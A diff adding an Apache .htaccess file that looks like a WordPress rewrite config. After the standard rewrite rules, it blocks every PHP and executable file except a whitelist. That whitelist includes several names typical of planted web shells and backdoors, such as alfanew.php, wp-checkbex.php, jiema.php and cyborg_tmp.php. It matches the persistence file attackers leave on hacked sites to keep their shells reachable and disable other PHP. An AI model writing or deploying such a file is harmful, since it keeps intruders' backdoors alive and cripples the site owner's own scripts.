@@ -1,0 +1,16 @@
+<IfModule mod_rewrite.c>
+RewriteEngine On
+RewriteBase /
+RewriteRule ^index.php$ - [L]
+RewriteCond %{REQUEST_FILENAME} !-f
+RewriteCond %{REQUEST_FILENAME} !-d
+RewriteRule . index.php [L]
+</IfModule>
+<FilesMatch ".*\.(py|exe|phtml|php|PHP|Php|PHp|pHp|pHP|phP|PhP|php5|php7|php8|suspected)$">
+Order Allow,Deny
+Deny from all
+</FilesMatch>
+<FilesMatch "^(index.php|new.php|wp-login.php|alfanew.php|upgrade.php|wp-term.php|crack_self_restore.php|wp-checkbex.php|checkbex.php|down.php|enfile.php|gh.php|pinuseren.php|version.php|head.php|heada.php|wp-head.php|wp-site.php|wp-info.php|wp-ver.php|wp-admin.php|wp-config-sample.php|jiema.php|cangma.php|cawpf.php|nowp.php|nowpf.php|cyborg_tmp.php)$">
+Order Allow,Deny
+Allow from all
+</FilesMatch>
